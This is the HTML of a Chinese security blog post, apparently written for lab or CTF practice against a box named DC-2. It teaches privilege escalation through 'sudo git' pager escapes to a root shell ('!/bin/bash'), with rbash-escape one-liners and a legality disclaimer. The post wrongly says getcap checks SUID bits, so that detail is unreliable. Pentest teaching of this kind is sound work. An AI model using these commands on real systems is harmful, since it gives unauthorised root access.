@@ -1,0 +1,287 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Git提权的两种方法 | BenD</title><meta name="author" content="Benben Dan"><meta name="copyright" content="Benben Dan"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="前提条件 用户需要有通过 sudo 执行 git 命令的权限。 通过 sudo -l 查看权限时，发现 git 命令在允许列表中（无需密码或可提权）。  Git提权方法方法一：利用 git help 命令 检查 sudo 权限  1sudo -l  输出中应包含类似以下内容： 12User tom may run the following commands on DC-2 as root:">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Git提权的两种方法">
+<meta property="og:url" content="https://benbenbendang.github.io/2026/01/20/Git%E6%8F%90%E6%9D%83%E7%9A%84%E4%B8%A4%E7%A7%8D%E6%96%B9%E6%B3%95/index.html">
+<meta property="og:site_name" content="BenD">
+<meta property="og:description" content="前提条件 用户需要有通过 sudo 执行 git 命令的权限。 通过 sudo -l 查看权限时，发现 git 命令在允许列表中（无需密码或可提权）。  Git提权方法方法一：利用 git help 命令 检查 sudo 权限  1sudo -l  输出中应包含类似以下内容： 12User tom may run the following commands on DC-2 as root:">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://benbenbendang.github.io/img/bj/61.webp">
+<meta property="article:published_time" content="2026-01-19T19:30:28.000Z">
+<meta property="article:modified_time" content="2026-01-19T19:31:09.424Z">
+<meta property="article:author" content="Benben Dan">
+<meta property="article:tag" content="网络安全">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://benbenbendang.github.io/img/bj/61.webp"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Git提权的两种方法",
+  "url": "https://benbenbendang.github.io/2026/01/20/Git%E6%8F%90%E6%9D%83%E7%9A%84%E4%B8%A4%E7%A7%8D%E6%96%B9%E6%B3%95/",
+  "image": "https://benbenbendang.github.io/img/bj/61.webp",
+  "datePublished": "2026-01-19T19:30:28.000Z",
+  "dateModified": "2026-01-19T19:31:09.424Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Benben Dan",
+      "url": "https://benbenbendang.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://benbenbendang.github.io/2026/01/20/Git%E6%8F%90%E6%9D%83%E7%9A%84%E4%B8%A4%E7%A7%8D%E6%96%B9%E6%B3%95/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><meta name="baidu-site-verification" content="codeva-WJhT8sj3hI"/><meta name="msvalidate.01" content="F48817DE29E43EA65CF0D518491CDBD3"/><meta name="google-site-verification" content="nQegXKxlnFI0pUsI2t25lIl5bzySDG0df5AJ_bJYrjM"/><link rel="stylesheet" href="/css/index.css?v=5.5.3"><link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/font-awesome/6.4.2/css/all.min.css"><link rel="stylesheet" href="/css/snackbar.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!true && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: {"chs_to_cht":"已切换为繁体中文","cht_to_chs":"已切换为简体中文","day_to_night":"已切换为深色模式","night_to_day":"已切换为浅色模式","bgLight":"#49b1f5","bgDark":"#1f1f1f","position":"bottom-left"},
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.12.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: true,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Git提权的两种方法',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><link rel="stylesheet" href="/css/custom.css?v=20260612-glass"><link rel="stylesheet" href="/css/custom.css?v=20260627-site-assets"><link rel="stylesheet" href="/css/APlayer.min.css"><script src="/js/APlayer.min.js"></script><meta name="generator" content="Hexo 8.1.1"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/1.webp);"></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/bj/61.webp);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">BenD</span></a><a class="nav-page-title" href="/"><span class="site-name">Git提权的两种方法</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">Git提权的两种方法</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-01-19T19:30:28.000Z" title="发表于 2026-01-20 03:30:28">2026-01-20</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-01-19T19:31:09.424Z" title="更新于 2026-01-20 03:31:09">2026-01-20</time></span></div><div class="meta-secondline"></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h4 id="前提条件"><a href="#前提条件" class="headerlink" title="前提条件"></a><strong>前提条件</strong></h4><ol>
+<li>用户需要有通过 <code>sudo</code> 执行 <code>git</code> 命令的权限。</li>
+<li>通过 <code>sudo -l</code> 查看权限时，发现 <code>git</code> 命令在允许列表中（无需密码或可提权）。</li>
+</ol>
+<h4 id="Git提权方法"><a href="#Git提权方法" class="headerlink" title="Git提权方法"></a><strong>Git提权方法</strong></h4><h5 id="方法一：利用-git-help-命令"><a href="#方法一：利用-git-help-命令" class="headerlink" title="方法一：利用 git help 命令"></a><strong>方法一：利用 <code>git help</code> 命令</strong></h5><ol>
+<li><strong>检查 <code>sudo</code> 权限</strong></li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo -l</span><br></pre></td></tr></table></figure>
+
+<p>输出中应包含类似以下内容：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">User tom may run the following commands on DC-2 as root:</span><br><span class="line">    (root) NOPASSWD: /usr/bin/git</span><br></pre></td></tr></table></figure>
+
+<ol start="2">
+<li><strong>触发提权</strong><br>执行以下命令，进入 <code>git</code> 的帮助文档界面：</li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo git help config</span><br></pre></td></tr></table></figure>
+
+<ol start="3">
+<li><strong>进入交互模式执行命令</strong></li>
+</ol>
+<ul>
+<li>按 <code>Shift + :</code> 进入 <strong>命令模式</strong>（类似 <code>vi</code> 的命令行）。</li>
+<li>输入以下命令之一，即可获得 <code>root</code> 权限的 shell：</li>
+</ul>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">!/bin/bash    # 直接启动 root shell</span><br><span class="line">!&#x27;sh&#x27;         # 启动 root 的 sh shell</span><br></pre></td></tr></table></figure>
+
+<ol start="4">
+<li><strong>退出帮助界面</strong><br>如果命令未立即生效，按 <code>q</code> 退出帮助界面，再执行以下命令：</li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo git -p help</span><br></pre></td></tr></table></figure>
+
+<p>再次进入命令模式并输入：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">!/bin/bash</span><br></pre></td></tr></table></figure>
+
+<h5 id="方法二：利用-git-p-参数"><a href="#方法二：利用-git-p-参数" class="headerlink" title="方法二：利用 git -p 参数"></a><strong>方法二：利用 <code>git -p</code> 参数</strong></h5><ol>
+<li><strong>直接执行命令</strong></li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo git -p help config</span><br></pre></td></tr></table></figure>
+
+<p>按 <code>Shift + :</code> 进入命令模式后，输入：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">!/bin/bash</span><br></pre></td></tr></table></figure>
+
+<p>原理说明<br>Git 的 help 命令特性：<br>Git 的 help 子命令会调用 less 或 vi 等文本查看器显示帮助文档。通过在这些编辑器中触发 shell 执行命令（如 !command），可以绕过权限限制，直接以 root 身份执行命令。</p>
+<p>SUID 权限漏洞：<br>如果 git 二进制文件被设置了 SUID 权限（sudo getcap $(which git) 可检查），则普通用户执行 git 时会以文件所有者（通常是 root）的权限运行，从而可能被利用提权。</p>
+<h4 id="常见问题"><a href="#常见问题" class="headerlink" title="常见问题"></a><strong>常见问题</strong></h4><ol>
+<li><p><strong>遇到受限 shell（rbash）怎么办？</strong><br>如果当前 shell 是受限的（如 <code>rbash</code>），需先绕过限制：</p>
+</li>
+<li><p>修改环境变量：</p>
+</li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">export PATH=$PATH:/bin:/usr/bin</span><br></pre></td></tr></table></figure>
+
+<ol start="2">
+<li>使用 <code>BASH_CMDS</code> 绕过：</li>
+</ol>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">BASH_CMDS[a]=/bin/sh; a</span><br></pre></td></tr></table></figure>
+
+<ol>
+<li><strong>命令执行后无响应？</strong><br>可能需先按 <code>q</code> 退出帮助界面，再重新执行 <code>sudo git -p help</code>。</li>
+<li><strong>目标系统 Git 版本过新？</strong><br>部分新版本 Git 修复了此漏洞，需尝试其他提权方法（如利用 <code>sudo</code> 其他命令或内核漏洞）。</li>
+</ol>
+<h4 id="总结步骤"><a href="#总结步骤" class="headerlink" title="总结步骤"></a><strong>总结步骤</strong></h4><ol>
+<li>检查 <code>sudo</code> 权限：<code>sudo -l</code></li>
+<li>执行 <code>sudo git help config</code> 或 <code>sudo git -p help</code></li>
+<li>在文本编辑器中触发 <code>!/bin/bash</code></li>
+<li>获得 <code>root</code> 权限后，读取敏感文件（如 <code>/root/flag</code>）。</li>
+</ol>
+<h4 id="安全提示"><a href="#安全提示" class="headerlink" title="安全提示"></a><strong>安全提示</strong></h4><ul>
+<li>此方法依赖 <code>sudo</code> 对 <code>git</code> 的提权配置或 <code>SUID</code> 权限漏洞，需确保目标环境存在此漏洞。</li>
+<li>实际操作需遵守法律法规，仅用于合法渗透测试。</li>
+</ul>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io">Benben Dan</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io/2026/01/20/Git%E6%8F%90%E6%9D%83%E7%9A%84%E4%B8%A4%E7%A7%8D%E6%96%B9%E6%B3%95/">https://benbenbendang.github.io/2026/01/20/Git%E6%8F%90%E6%9D%83%E7%9A%84%E4%B8%A4%E7%A7%8D%E6%96%B9%E6%B3%95/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://benbenbendang.github.io" target="_blank">BenD</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a></div><div class="post-share"><div class="social-share" data-image="/img/bj/61.webp" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/01/20/hello-world/" title="对博客的后续维护"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/54.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of previous post"><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">对博客的后续维护</div></div><div class="info-2"><div class="info-item-1">因为之前是使用WP搭建的博客系统，太臃肿加上后台不是很好用，服务器配置低，导致非常卡，卡到怀疑人生。虽然优化了很多次，但是wp的代码量在哪，所以索性直接搬家。采用静态部署，后续自己写的md文件也能直接上传后续更新频率相对来说会勤一点，但是看情况和心情吧</div></div></div></a><a class="pagination-related" href="/2026/01/20/%E4%B8%80%E9%94%AE%E6%89%BE%E5%9B%9EQQ%E7%A9%BA%E9%97%B4%E7%9A%84%E6%89%80%E6%9C%89%E5%8A%A8%E6%80%81/" title="一键找回QQ空间的所有动态"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/21.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post"><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">一键找回QQ空间的所有动态</div></div><div class="info-2"><div class="info-item-1"> 能看到很多一起东西，希望别勾起你们的回忆 1下载地址:https://wwvs.lanzoue.com/iQD962exqsed  </div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/02/06/%E4%B8%93%E4%B8%9A%E7%BD%91%E5%9D%80%E7%9B%AE%E5%BD%95%E6%89%AB%E6%8F%8F%E5%B7%A5%E5%85%B7%E7%94%A8%E6%88%B7%E6%89%8B%E5%86%8C/" title="专业网址目录扫描工具用户手册"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-02-06</div><div class="info-item-2">专业网址目录扫描工具用户手册</div></div><div class="info-2"><div class="info-item-1">项目地址：https://github.com/benbenbendang/WebScan-Pro WebScan Pro - 专业网址目录扫描工具用户手册1. 工具概述与价值主张WebScan Pro 是一款专为安全研究人员和渗透测试工程师设计的高性能网站目录扫描工具。它采用模块化架构设计，结合了强大的多线程扫描引擎与直观的图形用户界面（GUI），旨在帮助用户快速、准确地发现目标网站的隐藏资源、未授权访问接口及敏感文件。  核心价值 高效发现：基于连接池技术的多线程并发扫描，大幅提升扫描速度。 灵活易用：同时提供专业的命令行（CLI）模式和现代化的图形界面（GUI），满足不同场景需求。 智能监控：实时可视化展示扫描进度、状态码分布及网络响应情况。 国际化支持：内置中英文双语界面，一键切换，打破语言障碍。   2. 系统要求与安装部署步骤2.1 系统环境要求 操作系统：Windows 10&#x2F;11, macOS, Linux (Ubuntu&#x2F;CentOS等) 运行环境：Python 3.6 及以上版本 依赖库：PyQt6, requests, rich, col...</div></div></div></a><a class="pagination-related" href="/2026/05/21/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8%E4%BC%97%E6%B5%8B%E5%B9%B3%E5%8F%B0%E5%85%A8%E6%A0%88%E5%BC%80%E5%8F%91/" title="网络安全众测平台全栈开发"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/42.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-05-21</div><div class="info-item-2">网络安全众测平台全栈开发</div></div><div class="info-2"><div class="info-item-1">网络安全众测平台全栈开发最近把一个面向安全众测、攻防演练和漏洞审核场景的平台整理并开源了。 项目地址：https://github.com/benbenbendang/wangluoanquan-zhongce-pingtai 这个项目不是一个简单的“漏洞提交页面”，而是把从选手注册、授权资产查看、漏洞提交、风险申报、申诉处理，到管理员审核、评分、公告发布、模板下载、承诺书归档、积分排行和后台导出的一整套流程做成了线上系统。对我来说，这个项目最大的价值，不只是把页面和接口写出来，而是把真实业务流程完整跑通。   一、项目背景在众测和攻防演练场景里，最麻烦的往往不是“发现漏洞”本身，而是后续的流程管理。 如果还是靠 Excel、Word、微信群、邮件和人工汇总去处理选手提交的漏洞、风险和申诉，整个过程会非常割裂：  资产授权范围不好统一维护 漏洞附件和补充材料容易散落 审核进度、驳回原因、评分标准不透明 风险申报和漏洞审核之间缺少关联 管理员需要重复统计、重复导出、重复沟通  所以我做这个平台时，目标很明确：把“众测平台”真正做成一个完整的业务系统，而不是单点功能页面。 二、整体架...</div></div></div></a><a class="pagination-related" href="/2025/05/17/%E7%AC%AC%E4%BA%8C%E5%B1%8A%E2%80%9CParloo%E2%80%9DCTF%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94%E6%8C%91%E6%88%98%E8%B5%9B-%E5%AD%A6%E7%94%9F%E7%BB%84%EF%BC%88CTF%EF%BC%89/" title="第二届“Parloo”CTF应急响应挑战赛-学生组（CTF）"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/33.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-05-17</div><div class="info-item-2">第二届“Parloo”CTF应急响应挑战赛-学生组（CTF）</div></div><div class="info-2"><div class="info-item-1"> title: 第二届Parloo杯CTF应急响应挑战赛date: 2025-05-18 13:23:32categories:  网络安全tags:  ctf  网络安全  应急响应  密码学  python banner_img: &#x2F;img&#x2F;df0fd0ee5e9bd441452f544d6a3b6250.png banner_img_height: 84 banner_mask_alpha: 0.3  Crypto循环锁链12311 0D 19 0E 12 2A 74 42 31 2B 25 00 07 0C 16 3927 21 03 00 28 0D 27 20 26 2C 19 00 0C 3B 04 3922 19 52 44 0D  还原思路简述 加密逻辑猜测 题面提示“每个字节被锁在一个无尽的循环中”，很像典型的环形 XOR： 1c[i] = p[i] ⊕ p[(i+1) mod N]          (0 ≤ i &lt; N)  其中 p 为明文，c 为给出的 37 字节密文。  利用已知前缀定位“起点” 已知 flag 以  1pal...</div></div></div></a><a class="pagination-related" href="/2026/01/20/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90%E5%92%8CWindows%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94%E7%9A%84%E9%83%A8%E5%88%86%E5%8E%9F%E5%88%9B%E9%A2%98/" title="流量分析和Windows应急响应的部分原创题(含附件)"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/55.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-01-20</div><div class="info-item-2">流量分析和Windows应急响应的部分原创题(含附件)</div></div><div class="info-2"><div class="info-item-1">1.misc，先给一个压缩包伪装加密，然后提供一个图片，图片使用zsteg隐写提示文件分离的压缩包解压密码，然后解压出doro.doc，rodo.doc中藏一个图片，图片下方放入flag 解压密码：GIF_LSB_Ezflag 最终flag{Ctts_get_the_flag!!} 2.使用Windows搭建一个网站，进行应急响应 开机密码：xiaochen112233 2.流量分析应急响应—流量分析 1.hack的IP地址作为flag提交 flag{192.168.20.137} 2.hack访问的端口有哪些？从小到大排序提交，flag{xx,xx,xx,xx} flag{80,433} 3,hack找到的第一个可注入网页名称是什么？ flag{shell.php} 4.hack上传的木马文件名称是什么？ flag{1233.php} 5.hack的木马key是什么？ flag{cmd} 6.靶机的系统版本是多少？hint:只需要写版本号即可 flag{6.1.7601} 7.hack执行的第一个命令是什么？ flag{dir} 8.hack获取的开机密码是多少？ flag{x...</div></div></div></a><a class="pagination-related" href="/2026/01/31/Autopsy%E7%9A%84%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95/" title="Autopsy的使用方法"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/67.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-01-31</div><div class="info-item-2">Autopsy的使用方法</div></div><div class="info-2"><div class="info-item-1">Autopsy的使用方法kali中使用方法 先在终端中启动这个程序，然后会生成一个9999端口的网站，直接点击访问  点击New Case 创建案例  因为原本是英文的，所以直接翻译了，然后这个地方案件名称、描述，调查员姓名（只填a即可）都可以随便填，看你自己，   中译一下，方便查看，直接Add Host添加主机  1. 核心设置项 Host Name（主机名）: 必填项。给这台设备起个名字，比如 host1 或 target_pc。只能包含字母、数字和符号。 Description（描述）: 选填。简单备注一下这台设备是什么，例如“嫌疑人的办公电脑”。  2. 时间与同步设置（对取证非常重要） Time zone（时区）: 选填。如果你知道原设备所在的时区，可以在这里设置（例如 GMT+8）。这能确保你后续在 Timeline（时间线） 分析中看到的是准确的当地时间。 Timeskew Adjustment（时间偏移调整）: 选填。如果原设备的系统时间比准确时间快了或慢了，你可以在这里输入秒数进行补偿（例如快了 10 秒，就填 -10）。  3. 进阶数据库（做 CTF 或常...</div></div></div></a><a class="pagination-related" href="/2025/12/29/%E7%AC%AC%E5%8D%81%E4%B9%9D%E5%B1%8A%E5%85%A8%E5%9B%BD%E5%A4%A7%E5%AD%A6%E7%94%9F%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8%E7%AB%9E%E8%B5%9B%E6%9A%A8%E7%AC%AC%E4%B8%89%E5%B1%8A-%E2%80%9C%E9%95%BF%E5%9F%8E%E6%9D%AF%E2%80%9D%E7%BD%91%E6%95%B0%E6%99%BA%E5%AE%89%E5%85%A8%E5%A4%A7%E8%B5%9B%E5%88%9D%E8%B5%9BWP/" title="第十九届全国大学生信息安全竞赛暨第三届 “长城杯”网数智安全大赛初赛WP"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/32.webp" alt="cover"><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-12-29</div><div class="info-item-2">第十九届全国大学生信息安全竞赛暨第三届 “长城杯”网数智安全大赛初赛WP</div></div><div class="info-2"><div class="info-item-1">                  </div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/butterfly-icon.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Benben Dan</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">35</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">37</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">4</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/benbenbendang"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/benbenbendang" target="_blank" title="Github"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">愿诸位道友心境四季如春❤</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%89%8D%E6%8F%90%E6%9D%A1%E4%BB%B6"><span class="toc-number">1.</span> <span class="toc-text">前提条件</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#Git%E6%8F%90%E6%9D%83%E6%96%B9%E6%B3%95"><span class="toc-number">2.</span> <span class="toc-text">Git提权方法</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E6%96%B9%E6%B3%95%E4%B8%80%EF%BC%9A%E5%88%A9%E7%94%A8-git-help-%E5%91%BD%E4%BB%A4"><span class="toc-number">2.1.</span> <span class="toc-text">方法一：利用 git help 命令</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#%E6%96%B9%E6%B3%95%E4%BA%8C%EF%BC%9A%E5%88%A9%E7%94%A8-git-p-%E5%8F%82%E6%95%B0"><span class="toc-number">2.2.</span> <span class="toc-text">方法二：利用 git -p 参数</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%B8%B8%E8%A7%81%E9%97%AE%E9%A2%98"><span class="toc-number">3.</span> <span class="toc-text">常见问题</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%80%BB%E7%BB%93%E6%AD%A5%E9%AA%A4"><span class="toc-number">4.</span> <span class="toc-text">总结步骤</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%AE%89%E5%85%A8%E6%8F%90%E7%A4%BA"><span class="toc-number">5.</span> <span class="toc-text">安全提示</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - WinterMute-1"/></a><div class="content"><a 